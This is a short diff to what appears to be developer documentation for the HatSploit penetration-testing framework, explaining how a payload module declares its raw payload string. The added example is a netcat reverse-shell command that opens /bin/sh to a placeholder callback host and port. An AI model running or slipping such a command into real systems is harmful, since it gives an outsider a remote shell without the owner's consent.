@@ -44,6 +44,8 @@ class HatSploitPayload(Payload):
         }
     }
 
+    payload = None
+
     def run(self):
         option = self.parse_options(self.options)
 
@@ -56,6 +58,12 @@ class HatSploitPayload(Payload):
 ## Payload Rules
 
 You can remove the `options` section if you do not want your payload to require any options.
+
+Payload requires raw payload to be set at `payload` section. For example:
+
+```python
+payload = "nc :cbhost: :cbport: -e /bin/sh"
+```
 
 Payload requires these parameters set for [[HatSploit Handler]] to know how to send it to target:
 
